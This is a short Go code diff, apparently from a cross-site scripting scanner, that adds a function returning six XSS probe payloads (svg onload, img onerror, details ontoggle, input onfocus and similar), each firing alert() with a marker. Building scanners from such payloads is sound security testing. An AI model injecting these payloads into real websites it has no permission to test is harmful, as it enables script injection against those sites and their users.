@@ -42,6 +42,17 @@ func Verifiers(context, mark string) []string {
 	}
 }
 
+func Mutations(mark string) []string {
+	return []string{
+		"<sVg oNloAd=alert(" + mark + ")>",
+		"<svg/onload=alert(" + mark + ")>",
+		"<img src=x onerror=alert(" + mark + ")>",
+		"<details open ontoggle=alert(" + mark + ")>",
+		"<input autofocus onfocus=alert(" + mark + ")>",
+		"<svg><animate onbegin=alert(" + mark + ") attributeName=x dur=1s>",
+	}
+}
+
 func Load(path string) ([]string, error) {
 	data, err := os.ReadFile(path)
 	if err != nil {
